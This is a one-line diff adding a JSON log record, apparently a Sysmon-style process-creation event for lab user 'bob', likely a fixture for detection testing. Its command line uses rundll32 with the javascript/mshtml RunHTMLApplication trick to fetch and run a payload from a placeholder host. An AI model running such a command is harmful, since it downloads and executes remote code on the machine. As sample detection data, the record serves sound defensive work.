@@ -1,0 +1,1 @@
+{"EventID": 1, "Image": "C:\\Windows\\System32\\rundll32.exe", "CommandLine": "rundll32.exe javascript:\\..\\mshtml,RunHTMLApplication http://example.invalid/payload", "User": "LAB\\bob"}
